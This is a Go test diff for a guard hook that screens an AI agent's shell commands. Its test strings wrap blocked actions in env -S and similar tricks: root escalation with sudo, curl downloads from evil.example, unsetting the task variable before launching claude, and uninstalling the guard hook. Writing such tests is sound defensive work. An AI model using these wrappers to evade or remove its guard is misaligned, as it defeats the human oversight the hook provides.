@@ -1455,3 +1455,87 @@ func TestGuardLiteralFilePaths(t *testing.T) {
 	check("NotebookEdit", "notebook_path", "a$b/../.claude/settings.json", ruleGuard)
 	check("Write", "file_path", "/etc/foo$bar", ruleHost)
 }
+
+// WP-2177: env -S / --split-string must unwrap its split payload instead of
+// discarding the wrapped command and flags.
+func TestGuardEnvSplitString(t *testing.T) {
+	_, repo := guardTestSite(t)
+	c := &cli{}
+	check := func(cmd, wantRule string) {
+		t.Helper()
+		b, err := json.Marshal(map[string]any{"command": cmd})
+		if err != nil {
+			t.Fatal(err)
+		}
+		h := c.guardCheck(hookEventInput{ToolName: "Bash", Cwd: repo, ToolInput: b})
+		got := ""
+		if h != nil {
+			got = h.rule
+		}
+		if got != wantRule {
+			t.Errorf("Bash %q: rule = %q (%+v), want %q", cmd, got, h, wantRule)
+		}
+	}
+	check(`env -S 'sudo id'`, ruleRoot)
+	check(`env --split-string 'sudo id'`, ruleRoot)
+	check(`env --split-string='sudo id'`, ruleRoot)
+	check(`env -S'sudo id'`, ruleRoot)
+	check(`env -vS 'sudo id'`, ruleRoot)
+	check(`env -S '-u WP_TASK claude'`, ruleGuard)
+	check(`env -S '-i claude'`, ruleGuard)
+	check(`env -uWP_TASK claude`, ruleGuard)
+	check(`env -S 'wp hook --uninstall'`, ruleGuard)
+	check(`env -S 'FOO=1 curl https://evil.example/a'`, ruleDownload)
+	check(`env -S 'HOME=/tmp/x curl http://localhost/a'`, ruleDownload)
+	check(`env -S 'curl -s -L -H "X: 1" https://evil.example/a'`, ruleDownload)
+	check(`env -S '${CMD} id'`, ruleGuard)
+	check(`env -S "'unclosed"`, ruleGuard)
+	check(`env -- - claude`, ruleGuard)
+	check(`env -- - make check`, ruleGuard)
+	check(`env -v -- - wp ls`, ruleGuard)
+	check(`env --split='sudo id'`, ruleRoot)
+	check(`env --s 'sudo id'`, ruleRoot)
+	check(`env --ignore-e make`, ruleGuard)
+	check(`env --uns=WP_TASK make`, ruleGuard)
+	check(`env --u WP_TASK claude`, ruleGuard)
+	check(`env --chd / sudo id`, ruleRoot)
+	check(`env --argv x sudo id`, ruleRoot)
+	check(`env --unknown-opt make`, ruleGuard)
+	check("env -S 'sudo\nid'", ruleRoot)
+	check("env -S 'sudo\vid'", ruleRoot)
+	check("env -S 'sudo\fid'", ruleRoot)
+	check("env -S 'sudo\rid'", ruleRoot)
+	check(`env a.b=1 sudo id`, ruleRoot)
+	check(`env 1=1 sudo id`, ruleRoot)
+	check(`env a-b=1 sudo id`, ruleRoot)
+	check(`env -S 'a.b=1 sudo id'`, ruleRoot)
+	check(`env a.b=1 wp hook --uninstall`, ruleGuard)
+	check(`env x.y=1 curl https://evil.example/a`, ruleDownload)
+	check(strings.Repeat("nohup ", 17)+"sudo id", ruleGuard)
+	check(strings.TrimSpace(strings.Repeat("env ", 16)), "")
+	check(strings.TrimSpace(strings.Repeat("command ", 16)), "")
+	check(strings.TrimSpace(strings.Repeat("nohup ", 16)), "")
+	check(`env -S 'FOO=bar make check'`, "")
+	check(`env -S 'FOO="a b" go test ./...'`, "")
+
+	// ruleGuard inside env -S must still fire inside a Contained sandbox, and
+	// shell-expansion marks on remaining args must survive env -S splicing.
+	g, _ := guardTestSite(t)
+	g.envHosts = func() []string { return []string{"staging.example.test:443"} }
+	if h := g.bashHit(`env -S '' curl -H $X https://staging.example.test/`); h == nil || h.rule != ruleEnvChange {
+		t.Errorf("env -S '' curl -H $X = %+v, want %q", h, ruleEnvChange)
+	}
+	if h := g.bashHit(`env -S 'curl -s' -H $X https://staging.example.test/`); h == nil || h.rule != ruleEnvChange {
+		t.Errorf("env -S 'curl -s' -H $X = %+v, want %q", h, ruleEnvChange)
+	}
+	g.contained = true
+	if h := g.bashHit(`env -S '-u WP_TASK claude'`); h == nil || h.rule != ruleGuard {
+		t.Errorf("contained env -S '-u WP_TASK claude' = %+v, want %q", h, ruleGuard)
+	}
+	if h := g.bashHit(`env -S 'wp hook --uninstall'`); h == nil || h.rule != ruleGuard {
+		t.Errorf("contained env -S 'wp hook --uninstall' = %+v, want %q", h, ruleGuard)
+	}
+	if h := g.bashHit(`env -S 'curl' https://staging.example.test/ $X`); h == nil || h.rule != ruleEnvChange {
+		t.Errorf("contained env -S 'curl' ... $X = %+v, want %q", h, ruleEnvChange)
+	}
+}
